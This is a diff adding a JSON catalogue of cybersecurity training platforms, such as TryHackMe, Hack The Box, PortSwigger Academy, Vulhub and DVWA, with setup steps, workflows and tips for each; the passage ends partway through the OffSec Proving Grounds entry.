@@ -1,0 +1,4810 @@
+{
+  "platforms": [
+    {
+      "id": "tryhackme",
+      "name": "TryHackMe",
+      "url": "https://tryhackme.com",
+      "icon": "si:tryhackme",
+      "kind": "guided labs",
+      "level": "beginner-intermediate",
+      "pricing": "Free rooms available; subscription unlocks the AttackBox, full learning paths and premium rooms.",
+      "summary": "Browser-first guided labs organised into rooms and structured learning paths. Strong for building fundamentals before moving to harder platforms, with in-browser kali-style AttackBox so you need nothing locally.",
+      "best_for": [
+        "web",
+        "active-directory",
+        "linux-privesc",
+        "windows-privesc",
+        "network",
+        "forensics"
+      ],
+      "getting_started": [
+        {
+          "title": "Create an account",
+          "detail": "Register and verify your email. Free tier is enough to start many rooms; a subscription is needed for the AttackBox and most paths."
+        },
+        {
+          "title": "Choose: AttackBox or your own VM",
+          "detail": "Click 'Start AttackBox' for a browser Kali, or connect from your own machine over OpenVPN for lower latency and your own tooling."
+        },
+        {
+          "title": "Download your VPN config",
+          "detail": "Go to Access, pick a region, download the .ovpn file."
+        },
+        {
+          "title": "Connect the VPN",
+          "detail": "Run OpenVPN with your config, then confirm the tun interface and the 10.x address TryHackMe assigns you.",
+          "command": "sudo openvpn ~/Downloads/<user>.ovpn"
+        },
+        {
+          "title": "Verify connectivity",
+          "detail": "Check the tun0 interface exists and that you can reach the target IP shown on the room page.",
+          "command": "ip a show tun0 && ping -c2 <target-ip>"
+        },
+        {
+          "title": "Deploy the room machine",
+          "detail": "On the room page click 'Start Machine'. Wait for the IP to appear, then work through the task questions."
+        },
+        {
+          "title": "Submit flags",
+          "detail": "Answers and flags are typed into the answer box under each task; correct answers unlock the next task and award points."
+        }
+      ],
+      "workflow": [
+        "Read the room briefing and note the stated scope and target IP.",
+        "Enumerate services on the target with a full nmap scan before touching the web content.",
+        "Follow task questions as a checklist; each usually maps to one enumeration or exploitation step.",
+        "Use the room's hints only after a genuine attempt; many rooms gate the next step behind an answer.",
+        "Capture user and root/system flags from the filesystem and submit them.",
+        "Write your own notes as you go so the room becomes a reusable cheat sheet."
+      ],
+      "tips": [
+        "Prefer your own VM over the AttackBox once comfortable: the AttackBox has a time budget and higher latency.",
+        "If scans look empty or slow over VPN, lower timing and retransmits and confirm you are hitting the 10.x target, not your own tun IP.",
+        "Machines reset on a timer; extend the clock or redeploy if a box gets into a bad state after a failed exploit.",
+        "Paths (Jr Penetration Tester, CompTIA PenTest+) are more coherent than cherry-picking rooms when learning a topic end to end."
+      ],
+      "paths": [
+        {
+          "name": "Jr Penetration Tester",
+          "url": "https://tryhackme.com/path/outline/jrpenetrationtester",
+          "covers": [
+            "web",
+            "network",
+            "privesc",
+            "linux-privesc"
+          ]
+        },
+        {
+          "name": "Offensive Pentesting",
+          "url": "https://tryhackme.com/path/outline/pentesting",
+          "covers": [
+            "active-directory",
+            "web",
+            "windows-privesc",
+            "linux-privesc"
+          ]
+        },
+        {
+          "name": "Web Fundamentals",
+          "url": "https://tryhackme.com/path/outline/web",
+          "covers": [
+            "web",
+            "sqli",
+            "xss"
+          ]
+        },
+        {
+          "name": "Cyber Defense",
+          "url": "https://tryhackme.com/path/outline/blueteam",
+          "covers": [
+            "forensics",
+            "network"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "hackthebox",
+      "name": "Hack The Box (Labs)",
+      "url": "https://www.hackthebox.com",
+      "icon": "si:hackthebox",
+      "kind": "practice range",
+      "level": "intermediate-advanced",
+      "pricing": "Free tier with a rotating set of active and retired machines; VIP/VIP+ subscription unlocks the full retired library plus writeups.",
+      "summary": "The reference offensive practice range: realistic, unguided machines graded easy to insane, plus Pro Labs that emulate full enterprise networks. Retired machines come with official writeups for VIP members.",
+      "best_for": [
+        "active-directory",
+        "web",
+        "windows-privesc",
+        "linux-privesc",
+        "network",
+        "pwn"
+      ],
+      "getting_started": [
+        {
+          "title": "Register and join a region",
+          "detail": "Create an account, then pick a lab server (EU/US) close to you to reduce latency."
+        },
+        {
+          "title": "Choose Pwnbox or VPN",
+          "detail": "Pwnbox is a browser Parrot instance (metered on free tier). For full control, download the lab VPN pack instead."
+        },
+        {
+          "title": "Download the VPN pack",
+          "detail": "From the Labs 'Connection' panel, select your assigned server and download the .ovpn file."
+        },
+        {
+          "title": "Connect and verify",
+          "detail": "Start OpenVPN, then confirm the tun interface and that your machine shows as connected on the dashboard.",
+          "command": "sudo openvpn ~/Downloads/lab_<user>.ovpn && ip a show tun0"
+        },
+        {
+          "title": "Spawn a machine",
+          "detail": "On an active or retired box, click 'Spawn'/'Join' to get the target IP."
+        },
+        {
+          "title": "Submit flags",
+          "detail": "Each box has a user.txt and root.txt flag; paste the hash into the box's submit field to score. Active boxes count toward rank; retired ones do not."
+        }
+      ],
+      "workflow": [
+        "Full TCP port scan, then targeted service/version scans on open ports.",
+        "Enumerate each service deeply (web vhosts, SMB shares, SNMP, LDAP) before searching for exploits.",
+        "Get an initial foothold as a low-privileged user and grab user.txt.",
+        "Run privilege-escalation enumeration (LinPEAS/WinPEAS, manual checks) to reach root/SYSTEM.",
+        "Grab root.txt and, if learning, compare against the official retired-box writeup.",
+        "Keep a per-box log of every credential, hash and path for pivoting and for your own notes."
+      ],
+      "tips": [
+        "Do not submit flags from writeups on active boxes; focus on active machines only when you want ranked points.",
+        "If the whole subnet is unreachable, your VPN pack is for the wrong server region: download the pack matching the box's server.",
+        "Many AD boxes expect you to chain small misconfigurations; dump everything into BloodHound before guessing.",
+        "Spawn resets clear your foothold; stabilise shells and persist notes/creds locally before resetting."
+      ],
+      "paths": [
+        {
+          "name": "Starting Point",
+          "url": "https://app.hackthebox.com/starting-point",
+          "covers": [
+            "web",
+            "network",
+            "linux-privesc"
+          ]
+        },
+        {
+          "name": "Pro Labs (Dante, Zephyr, etc.)",
+          "url": "https://www.hackthebox.com/hacker/pro-labs",
+          "covers": [
+            "active-directory",
+            "windows-privesc",
+            "network"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "hackthebox-academy",
+      "name": "Hack The Box Academy",
+      "url": "https://academy.hackthebox.com",
+      "icon": "si:hackthebox",
+      "kind": "guided labs",
+      "level": "all levels",
+      "pricing": "Some modules free; most require 'cubes' bought with a subscription (Student/Annual tiers). Paths map to HTB certifications (CPTS, CBBH, CDSA).",
+      "summary": "Theory-plus-hands-on modules that teach a topic then drop you into a graded lab. The curriculum behind HTB's own certs (CPTS, CBBH), far more structured than the Labs machines.",
+      "best_for": [
+        "web",
+        "active-directory",
+        "linux-privesc",
+        "windows-privesc",
+        "network"
+      ],
+      "getting_started": [
+        {
+          "title": "Create the Academy account",
+          "detail": "Academy is a separate login from the main HTB Labs account."
+        },
+        {
+          "title": "Pick a job-role path",
+          "detail": "Start from a path (e.g. Penetration Tester) rather than isolated modules so prerequisites are respected."
+        },
+        {
+          "title": "Spawn the module target",
+          "detail": "Inside a module, click 'Start Instance' to get a spawned target plus a Pwnbox if you don't use your own VM."
+        },
+        {
+          "title": "Answer module questions",
+          "detail": "Each section ends with a question answered by running the taught technique against the target; correct answers mark progress."
+        }
+      ],
+      "workflow": [
+        "Read the section, run the exact commands shown against the spawned target.",
+        "Attempt the end-of-section question before reading ahead.",
+        "Re-run techniques with variations to build muscle memory, not just to pass the question.",
+        "Take the module's skills assessment at the end as an unguided mini-box."
+      ],
+      "tips": [
+        "The Penetration Tester path is the CPTS syllabus; completing it is the intended prep for that exam.",
+        "Cubes are consumed by spawning targets, so plan sessions rather than idling instances.",
+        "Use your own VM connected via the module VPN to keep your notes and tooling across modules."
+      ],
+      "paths": [
+        {
+          "name": "Penetration Tester (CPTS prep)",
+          "url": "https://academy.hackthebox.com/path/preview/penetration-tester",
+          "covers": [
+            "active-directory",
+            "web",
+            "linux-privesc",
+            "windows-privesc"
+          ]
+        },
+        {
+          "name": "Bug Bounty Hunter (CBBH prep)",
+          "url": "https://academy.hackthebox.com/path/preview/bug-bounty-hunter",
+          "covers": [
+            "web",
+            "sqli",
+            "xss",
+            "ssrf"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "root-me",
+      "name": "Root-Me",
+      "url": "https://www.root-me.org",
+      "icon": "si:rootme",
+      "kind": "wargame",
+      "level": "all levels",
+      "pricing": "Free; optional paid access to dedicated virtual environments for some challenges.",
+      "summary": "A large, long-running French/English challenge platform organised by category (web, crypto, cracking, forensics, network, realist). Thousands of bite-sized challenges graded by points, excellent for drilling a single skill.",
+      "best_for": [
+        "web",
+        "crypto",
+        "reverse",
+        "forensics",
+        "network",
+        "sqli"
+      ],
+      "getting_started": [
+        {
+          "title": "Register",
+          "detail": "Create a free account to track solves and score."
+        },
+        {
+          "title": "Pick a category",
+          "detail": "Challenges are grouped (Web-Server, Web-Client, Cryptanalysis, Cracking, Forensic, Network, App-System, App-Script, Programming, Realist)."
+        },
+        {
+          "title": "Read the challenge statement",
+          "detail": "Most challenges give you a target URL or a downloadable file and ask for a validation password/flag."
+        },
+        {
+          "title": "Submit the validation password",
+          "detail": "Find the hidden password/flag and submit it on the challenge page to score and unlock the next difficulty."
+        }
+      ],
+      "workflow": [
+        "Start at low difficulty in one category and climb; later challenges assume earlier techniques.",
+        "For web challenges, work directly against the provided target with a proxy in front.",
+        "For cracking/reverse, download the binary and analyse it locally.",
+        "Use the per-challenge forum and language-tagged solutions only after attempting."
+      ],
+      "tips": [
+        "Challenge content is bilingual; switch the interface language if a statement is ambiguous.",
+        "Some app/system challenges require an SSH drop-box provided per challenge; read the connection details carefully.",
+        "Points are weighted by solve rate, so rare solves are worth chasing for ranking."
+      ],
+      "paths": [
+        {
+          "name": "Web - Server challenges",
+          "url": "https://www.root-me.org/en/Challenges/Web-Server/",
+          "covers": [
+            "web",
+            "sqli",
+            "path-traversal",
+            "file-upload"
+          ]
+        },
+        {
+          "name": "Cryptanalysis challenges",
+          "url": "https://www.root-me.org/en/Challenges/Cryptanalysis/",
+          "covers": [
+            "crypto",
+            "weak-crypto"
+          ]
+        },
+        {
+          "name": "Cracking challenges",
+          "url": "https://www.root-me.org/en/Challenges/Cracking/",
+          "covers": [
+            "reverse"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "portswigger-academy",
+      "name": "PortSwigger Web Security Academy",
+      "url": "https://portswigger.net/web-security",
+      "icon": "si:portswigger",
+      "kind": "guided labs",
+      "level": "all levels",
+      "pricing": "Completely free, including all labs; made by the Burp Suite vendor.",
+      "summary": "The definitive free web-security training: concise theory per vulnerability class followed by interactive labs of escalating difficulty. Pairs directly with Burp Suite and underpins the Burp Suite Certified Practitioner exam.",
+      "best_for": [
+        "web",
+        "sqli",
+        "xss",
+        "ssrf",
+        "xxe",
+        "csrf",
+        "ssti",
+        "deserialization",
+        "request-smuggling",
+        "auth-bypass",
+        "idor"
+      ],
+      "getting_started": [
+        {
+          "title": "Create a free account",
+          "detail": "Needed only to track lab completion; all content is free."
+        },
+        {
+          "title": "Set up Burp Suite",
+          "detail": "Install Burp (Community is enough for most labs) and configure the browser/Burp proxy so lab traffic flows through it."
+        },
+        {
+          "title": "Open a topic, then 'Access the lab'",
+          "detail": "Each lab spins up a unique instance URL; the goal banner at the top states the win condition."
+        },
+        {
+          "title": "Solve and auto-verify",
+          "detail": "Labs detect the solve condition automatically (e.g. stealing a cookie, deleting a user) and flip to 'Solved' - no flag to paste."
+        }
+      ],
+      "workflow": [
+        "Read the topic page, then the lab's specific objective.",
+        "Proxy all traffic through Burp and map the app in the HTTP history.",
+        "Reproduce the vulnerability class manually before reaching for Intruder/automation.",
+        "Use Repeater to iterate payloads; use the lab's 'Victim' simulation for client-side bugs.",
+        "Confirm the solve banner; read the official solution to compare technique."
+      ],
+      "tips": [
+        "Apprentice labs teach the pattern; Practitioner and Expert labs add real-world friction (WAFs, filters, chaining).",
+        "The 'Mystery lab challenge' tests identification without telling you the bug class - good exam prep.",
+        "Burp's embedded browser avoids proxy/cert setup headaches; use it if system proxying is fiddly."
+      ],
+      "paths": [
+        {
+          "name": "All topics (SQLi, XSS, SSRF, ...)",
+          "url": "https://portswigger.net/web-security/all-topics",
+          "covers": [
+            "sqli",
+            "xss",
+            "ssrf",
+            "xxe",
+            "csrf",
+            "ssti",
+            "deserialization"
+          ]
+        },
+        {
+          "name": "All labs",
+          "url": "https://portswigger.net/web-security/all-labs",
+          "covers": [
+            "web",
+            "auth-bypass",
+            "idor",
+            "request-smuggling"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "overthewire",
+      "name": "OverTheWire",
+      "url": "https://overthewire.org/wargames/",
+      "icon": "lucide:square-terminal",
+      "kind": "wargame",
+      "level": "beginner-intermediate",
+      "pricing": "Free.",
+      "summary": "Classic SSH-based wargames. Bandit teaches Linux and shell fundamentals; later games (Natas, Leviathan, Narnia, Behemoth) move into web and binary exploitation. The canonical starting point for terminal literacy.",
+      "best_for": [
+        "linux-privesc",
+        "web",
+        "pwn",
+        "reverse",
+        "crypto"
+      ],
+      "getting_started": [
+        {
+          "title": "Pick a game",
+          "detail": "Start with Bandit for Linux basics; Natas for web; Narnia/Behemoth for binary exploitation."
+        },
+        {
+          "title": "SSH to the level",
+          "detail": "Each level is a user you SSH into; the port and host are on the game page.",
+          "command": "ssh bandit0@bandit.labs.overthewire.org -p 2220"
+        },
+        {
+          "title": "Find the next password",
+          "detail": "The password for level N+1 is hidden somewhere accessible to level N; read the level goal."
+        },
+        {
+          "title": "Progress",
+          "detail": "Use each discovered password to log in as the next level user and repeat."
+        }
+      ],
+      "workflow": [
+        "Read the level page for the stated goal and allowed techniques.",
+        "Enumerate the home directory and any hinted files.",
+        "Apply exactly one new concept per level (pipes, find, setuid, cron, etc.).",
+        "Record each password; there is no server-side scoreboard."
+      ],
+      "tips": [
+        "Natas passwords are stored in the HTML/source or server responses - view source and inspect headers.",
+        "Narnia/Behemoth are 32-bit; disable ASLR locally only to understand, but the server environment is fixed.",
+        "SSH host keys change rarely; a key-mismatch warning usually means you typed the wrong host/port."
+      ],
+      "paths": [
+        {
+          "name": "Bandit (Linux basics)",
+          "url": "https://overthewire.org/wargames/bandit/",
+          "covers": [
+            "linux-privesc"
+          ]
+        },
+        {
+          "name": "Natas (web)",
+          "url": "https://overthewire.org/wargames/natas/",
+          "covers": [
+            "web",
+            "auth-bypass"
+          ]
+        },
+        {
+          "name": "Narnia (binary)",
+          "url": "https://overthewire.org/wargames/narnia/",
+          "covers": [
+            "pwn",
+            "buffer-overflow"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "picoctf",
+      "name": "picoCTF",
+      "url": "https://picoctf.org",
+      "icon": "lucide:flag",
+      "kind": "ctf platform",
+      "level": "beginner",
+      "pricing": "Free; run by Carnegie Mellon University.",
+      "summary": "A beginner-focused CTF with a permanent practice gym (picoGym) in addition to the annual competition. Challenges span web, crypto, reverse, forensics, pwn and general skills, with gentle on-ramps.",
+      "best_for": [
+        "web",
+        "crypto",
+        "reverse",
+        "forensics",
+        "pwn",
+        "misc"
+      ],
+      "getting_started": [
+        {
+          "title": "Create an account",
+          "detail": "Register on picoctf.org to access picoGym and competition events."
+        },
+        {
+          "title": "Open picoGym",
+          "detail": "The practice area holds all retired challenges, filterable by category and difficulty."
+        },
+        {
+          "title": "Launch resources",
+          "detail": "Some challenges provide a webshell or an on-demand instance/port; others give downloadable files."
+        },
+        {
+          "title": "Submit the flag",
+          "detail": "Flags follow the picoCTF{...} format and are pasted into the challenge."
+        }
+      ],
+      "workflow": [
+        "Filter picoGym by category to drill one skill at a time.",
+        "Download provided artifacts into an isolated working directory.",
+        "Use the built-in webshell when you lack a local toolchain.",
+        "Read the hints (they cost nothing in the gym) when truly stuck."
+      ],
+      "tips": [
+        "picoGym is ideal first-ever CTF practice; difficulty labels are reliable.",
+        "Keep the picoCTF{} wrapper exactly as found - partial flags won't validate.",
+        "The annual event is team-based and timed; the gym is solo and permanent."
+      ],
+      "paths": [
+        {
+          "name": "picoGym practice challenges",
+          "url": "https://play.picoctf.org/practice",
+          "covers": [
+            "web",
+            "crypto",
+            "reverse",
+            "forensics",
+            "pwn"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "pentesterlab",
+      "name": "PentesterLab",
+      "url": "https://pentesterlab.com",
+      "icon": "lucide:flask-conical",
+      "kind": "guided labs",
+      "level": "intermediate-advanced",
+      "pricing": "Limited free exercises; PentesterLab PRO subscription unlocks the full catalogue and badges.",
+      "summary": "Focused, bug-class-oriented web exercises built around real CVEs and vulnerability patterns (JWT, serialization, SQLi, auth). Strong depth on exploitation mechanics and token/crypto flaws.",
+      "best_for": [
+        "web",
+        "sqli",
+        "deserialization",
+        "auth-bypass",
+        "weak-crypto",
+        "code-injection"
+      ],
+      "getting_started": [
+        {
+          "title": "Register",
+          "detail": "Create an account; some introductory exercises are free, the bulk needs PRO."
+        },
+        {
+          "title": "Pick a badge/track",
+          "detail": "Exercises are grouped into badges (e.g. Essential, Serialize, White) that build a topic."
+        },
+        {
+          "title": "Use the hosted lab or ISO",
+          "detail": "Most exercises run in-browser; some ship as a bootable ISO/VM you run locally."
+        },
+        {
+          "title": "Complete the objective",
+          "detail": "Each exercise states a concrete exploitation goal and validates completion to award the badge."
+        }
+      ],
+      "workflow": [
+        "Read the exercise's CVE/technique background first.",
+        "Reproduce the bug by hand to understand the primitive, not just copy the payload.",
+        "Chain the primitive to the stated impact (RCE, auth bypass, data theft).",
+        "Finish a whole badge to consolidate a class before moving on."
+      ],
+      "tips": [
+        "The JWT/token and serialization tracks are among the best explanations of those bug classes anywhere.",
+        "Exercises are deliberately narrow; treat them as mechanics drills, not full engagements.",
+        "Badges are good portfolio evidence of specific skills."
+      ],
+      "paths": [
+        {
+          "name": "Exercises by badge",
+          "url": "https://pentesterlab.com/exercises",
+          "covers": [
+            "web",
+            "sqli",
+            "deserialization",
+            "auth-bypass"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "vulnhub",
+      "name": "VulnHub",
+      "url": "https://www.vulnhub.com",
+      "icon": "lucide:box",
+      "kind": "vulnerable app",
+      "level": "all levels",
+      "pricing": "Free.",
+      "summary": "A catalogue of downloadable intentionally vulnerable VM images you run locally. No accounts, no time limits - ideal for offline, boot-to-root practice and for building an isolated home lab.",
+      "best_for": [
+        "linux-privesc",
+        "windows-privesc",
+        "web",
+        "network",
+        "privesc"
+      ],
+      "getting_started": [
+        {
+          "title": "Pick a VM",
+          "detail": "Browse by name or series; read community notes for difficulty and intended goal (usually boot-to-root)."
+        },
+        {
+          "title": "Download and verify",
+          "detail": "Download the OVA/VMDK and check the provided checksum before importing."
+        },
+        {
+          "title": "Import into your hypervisor",
+          "detail": "Import into VirtualBox/VMware on a host-only or isolated NAT network; never bridge a vulnerable VM to your LAN."
+        },
+        {
+          "title": "Find the target IP",
+          "detail": "Discover the VM on the host-only network, then begin enumeration.",
+          "command": "sudo nmap -sn 192.168.56.0/24"
+        },
+        {
+          "title": "Capture the proof",
+          "detail": "Goals are local files (proof.txt/root flags) - there is no server to submit to; writeups are the verification."
+        }
+      ],
+      "workflow": [
+        "Place the attacker VM and target on the same isolated host-only network.",
+        "Host-discover, then full port/service scan the target.",
+        "Enumerate services, find a foothold, escalate to root/Administrator.",
+        "Write up the path; compare with community writeups linked on the VM page."
+      ],
+      "tips": [
+        "Some older VMs get a DHCP IP that differs from writeups; always re-discover rather than trusting a hardcoded address.",
+        "Keep vulnerable VMs off the internet and your real network - host-only or an isolated vSwitch only.",
+        "VulnHub mirrors OSCP-like boxes; the 'OSCP-like' community lists are good exam prep."
+      ],
+      "paths": [
+        {
+          "name": "Browse all VMs",
+          "url": "https://www.vulnhub.com/",
+          "covers": [
+            "linux-privesc",
+            "web",
+            "privesc"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "vulhub",
+      "name": "Vulhub",
+      "url": "https://vulhub.org",
+      "icon": "si:docker",
+      "kind": "vulnerable app",
+      "level": "intermediate-advanced",
+      "pricing": "Free and open source.",
+      "summary": "A library of pre-built docker-compose environments reproducing specific CVEs in real software (Struts, Weblogic, Confluence, Log4Shell, etc.). The fastest way to study a known CVE's exploitation in a controlled, disposable container.",
+      "best_for": [
+        "web",
+        "rce",
+        "deserialization",
+        "command-injection",
+        "supply-chain",
+        "cms"
+      ],
+      "getting_started": [
+        {
+          "title": "Install Docker + compose",
+          "detail": "You need a working Docker Engine with the compose plugin.",
+          "command": "sudo pacman -S docker docker-compose && sudo systemctl enable --now docker"
+        },
+        {
+          "title": "Clone the repo",
+          "detail": "Get the full collection of environments.",
+          "command": "git clone https://github.com/vulhub/vulhub"
+        },
+        {
+          "title": "Enter a CVE directory",
+          "detail": "Each vulnerable app/version lives in its own folder with a README explaining the bug.",
+          "command": "cd vulhub/<app>/<CVE>"
+        },
+        {
+          "title": "Bring the environment up",
+          "detail": "Start the vulnerable stack in the background.",
+          "command": "docker compose up -d"
+        },
+        {
+          "title": "Exploit against localhost",
+          "detail": "Follow the folder README; the target is exposed on a local port (e.g. 127.0.0.1:8080)."
+        },
+        {
+          "title": "Tear it down",
+          "detail": "Always destroy the environment when done so no vulnerable service lingers.",
+          "command": "docker compose down -v"
+        }
+      ],
+      "workflow": [
+        "Read the per-CVE README; it documents the affected version and the exact PoC.",
+        "Bring up the stack and confirm the service responds on its mapped port.",
+        "Send the documented exploit request, then vary it to understand the root cause.",
+        "Inspect container logs/filesystem to see the exploit's effect, then tear down."
+      ],
+      "tips": [
+        "These containers are deliberately vulnerable - run them on an isolated host, never on a public interface.",
+        "Mapped ports differ per environment; read the compose file to confirm the port before scanning.",
+        "Pair Vulhub with CVEDeck entries: reproduce the CVE here to verify your understanding of the advisory."
+      ],
+      "paths": [
+        {
+          "name": "Environments index",
+          "url": "https://github.com/vulhub/vulhub",
+          "covers": [
+            "rce",
+            "deserialization",
+            "command-injection",
+            "web"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "juice-shop",
+      "name": "OWASP Juice Shop",
+      "url": "https://owasp.org/www-project-juice-shop/",
+      "icon": "si:owasp",
+      "kind": "vulnerable app",
+      "level": "beginner-intermediate",
+      "pricing": "Free and open source.",
+      "summary": "A modern, deliberately insecure single-page JavaScript shop covering the full OWASP Top 10 and beyond. Self-hosted, with a built-in scoreboard and progressive hints, so it doubles as a CTF.",
+      "best_for": [
+        "web",
+        "sqli",
+        "xss",
+        "idor",
+        "auth-bypass",
+        "ssrf",
+        "xxe"
+      ],
+      "getting_started": [
+        {
+          "title": "Run it locally",
+          "detail": "Easiest via Docker; the app then serves on port 3000.",
+          "command": "docker run --rm -p 3000:3000 bkimminich/juice-shop"
+        },
+        {
+          "title": "Open the shop",
+          "detail": "Browse to http://localhost:3000 and explore like a normal user first."
+        },
+        {
+          "title": "Find the scoreboard",
+          "detail": "The hidden scoreboard tracks every challenge; discovering it is itself the first challenge."
+        },
+        {
+          "title": "Solve challenges",
+          "detail": "Completing a vulnerability (e.g. an injection) auto-registers on the scoreboard - no manual flag entry."
+        }
+      ],
+      "workflow": [
+        "Proxy the SPA through Burp/ZAP to see the REST API behind the frontend.",
+        "Map endpoints, then target each OWASP category systematically.",
+        "Use the tiered hint system (text, then code, then video) only when stuck.",
+        "Track progress on the scoreboard and aim for 100% including the harder six-star challenges."
+      ],
+      "tips": [
+        "Most logic lives in the client-side JS and the /api and /rest endpoints - read the bundled JS.",
+        "Challenge notifications can be configured; enable them so solves are obvious.",
+        "Great for teaching because it maps one-to-one with the OWASP Top 10."
+      ],
+      "paths": [
+        {
+          "name": "Project page and companion guide",
+          "url": "https://owasp.org/www-project-juice-shop/",
+          "covers": [
+            "web",
+            "sqli",
+            "xss",
+            "idor",
+            "auth-bypass"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "dvwa",
+      "name": "DVWA",
+      "url": "https://github.com/digininja/DVWA",
+      "icon": "lucide:bug",
+      "kind": "vulnerable app",
+      "level": "beginner",
+      "pricing": "Free and open source.",
+      "summary": "Damn Vulnerable Web Application: a small PHP/MySQL app with classic vulnerabilities (SQLi, XSS, command injection, file upload) each exposed at four selectable security levels. The canonical teaching target for web basics.",
+      "best_for": [
+        "web",
+        "sqli",
+        "xss",
+        "command-injection",
+        "file-upload",
+        "csrf"
+      ],
+      "getting_started": [
+        {
+          "title": "Deploy it",
+          "detail": "Run via Docker for the quickest setup; the app serves on port 80 of the container.",
+          "command": "docker run --rm -it -p 8080:80 ghcr.io/digininja/dvwa"
+        },
+        {
+          "title": "Set up the database",
+          "detail": "Browse to the app, log in with admin/password, and click 'Create / Reset Database' on the setup page."
+        },
+        {
+          "title": "Choose a security level",
+          "detail": "Use DVWA Security to set Low/Medium/High/Impossible; each raises the difficulty of every module."
+        },
+        {
+          "title": "Work through modules",
+          "detail": "Each left-menu item is one vulnerability class; there is no scoreboard - the lesson is comparing levels."
+        }
+      ],
+      "workflow": [
+        "Solve each module at Low to see the raw bug, then at Medium/High to defeat partial fixes.",
+        "Read the 'View Source' button to compare vulnerable and hardened code per level.",
+        "Use Impossible level as the reference for how the bug should be fixed.",
+        "Proxy requests to replay and tamper payloads."
+      ],
+      "tips": [
+        "Impossible level is intentionally secure - use it to learn the correct remediation.",
+        "Keep DVWA strictly local; it is trivially exploitable by design.",
+        "Pair each module with the matching PortSwigger topic for deeper theory."
+      ],
+      "paths": [
+        {
+          "name": "DVWA repository",
+          "url": "https://github.com/digininja/DVWA",
+          "covers": [
+            "sqli",
+            "xss",
+            "command-injection",
+            "file-upload"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "cyberdefenders",
+      "name": "CyberDefenders",
+      "url": "https://cyberdefenders.org",
+      "icon": "si:cyberdefenders",
+      "kind": "practice range",
+      "level": "intermediate-advanced",
+      "pricing": "Free challenges (CyberDefenders Blue Team labs); subscription for additional content and career paths.",
+      "summary": "Blue-team/DFIR focused platform: downloadable artifacts (PCAPs, memory images, disk images, logs) with question-driven investigations. The defensive counterpart to the offensive ranges.",
+      "best_for": [
+        "forensics",
+        "network",
+        "misc",
+        "info-disclosure"
+      ],
+      "getting_started": [
+        {
+          "title": "Register",
+          "detail": "Create a free account to access Blue Team labs and track scores."
+        },
+        {
+          "title": "Pick a lab/CTF",
+          "detail": "Each lab provides a downloadable evidence package and a scenario brief."
+        },
+        {
+          "title": "Download the artifacts",
+          "detail": "Verify the archive hash, extract into an isolated analysis directory."
+        },
+        {
+          "title": "Answer the questions",
+          "detail": "Investigations are scored by submitting precise answers (hashes, IPs, timestamps) to each question."
+        }
+      ],
+      "workflow": [
+        "Read the scenario and the question set - the questions define what to look for.",
+        "Pick the right tool per artifact: Wireshark/tshark for PCAP, Volatility for memory, Autopsy for disk.",
+        "Pivot between artifacts to corroborate a timeline.",
+        "Submit exact-format answers; many are case- and format-sensitive."
+      ],
+      "tips": [
+        "Treat every downloaded artifact as live malware: analyse in an isolated VM.",
+        "Answers often require exact timestamps/hashes - copy, don't retype.",
+        "Great prep for GCFA/GCIH-style investigative skills."
+      ],
+      "paths": [
+        {
+          "name": "Blue Team CTF labs",
+          "url": "https://cyberdefenders.org/blueteam-ctf-challenges/",
+          "covers": [
+            "forensics",
+            "network"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "letsdefend",
+      "name": "LetsDefend",
+      "url": "https://letsdefend.io",
+      "icon": "lucide:shield-check",
+      "kind": "guided labs",
+      "level": "beginner-intermediate",
+      "pricing": "Free tier with limited alerts; subscription for full SOC analyst paths and all investigations.",
+      "summary": "A simulated SOC: you work a live-feeling alert queue in a browser SIEM/EDR, investigate, and close cases. Teaches blue-team triage, detection and incident handling hands-on.",
+      "best_for": [
+        "forensics",
+        "network",
+        "email",
+        "misc"
+      ],
+      "getting_started": [
+        {
+          "title": "Register",
+          "detail": "Create an account; the free tier gives a taste of the alert queue and some training."
+        },
+        {
+          "title": "Open the Monitoring queue",
+          "detail": "Alerts arrive in a simulated SOC console with endpoint, log and email context."
+        },
+        {
+          "title": "Investigate an alert",
+          "detail": "Use the built-in tools (log search, endpoint, email analysis, sandbox) to determine true/false positive."
+        },
+        {
+          "title": "Close with a verdict",
+          "detail": "Classify the alert and document the investigation; the platform grades your handling."
+        }
+      ],
+      "workflow": [
+        "Triage the alert: what fired, on which host/user, and why.",
+        "Pull related logs, endpoint activity and email headers to build context.",
+        "Detonate suspicious files/URLs in the provided sandbox.",
+        "Decide true/false positive, contain if needed, and write the case notes."
+      ],
+      "tips": [
+        "Follow a consistent triage method; the scoring rewards process, not just the final verdict.",
+        "Email and endpoint investigations reuse the same evidence - correlate rather than analysing in isolation.",
+        "Good bridge from theory to a real SOC analyst role."
+      ],
+      "paths": [
+        {
+          "name": "SOC Analyst learning path",
+          "url": "https://letsdefend.io/path/soc-analyst-learning-path",
+          "covers": [
+            "forensics",
+            "network",
+            "email"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "offsec-proving-grounds",
+      "name": "OffSec Proving Grounds",
+      "url": "https://www.offsec.com/labs/",
+      "icon": "lucide:target",
+      "kind": "practice range",
+      "level": "intermediate-advanced",
+      "pricing": "Proving Grounds Play (free, community boxes); Proving Grounds Practice (paid) with OffSec-vetted, OSCP-style machines.",
+      "summary": "OffSec's hands-on ranges. Play is a free rotating set of community machines; Practice is a curated, OSCP-aligned set with official walkthroughs - the closest practice to the real OSCP exam environment.",
+      "best_for": [
+        "linux-privesc",
+        "windows-privesc",
+        "web",
+        "active-directory",
+        "network"
+      ],
+      "getting_started": [
+        {
+          "title": "Choose Play or Practice",
+          "detail": "Play is free with limited concurrent machines; Practice is subscription and OSCP-aligned."
+        },
+        {
+          "title": "Download the VPN pack",
+          "detail": "Connect from your own Kali over the provided OpenVPN configuration.",
+          "command": "sudo openvpn ~/Downloads/pg.ovpn && ip a show tun0"
+        },
+        {
+          "title": "Spin up a machine",
+          "detail": "Start a box from the dashboard to get its IP and (on Practice) difficulty/rating."
+        },
+        {
+          "title": "Submit flags",
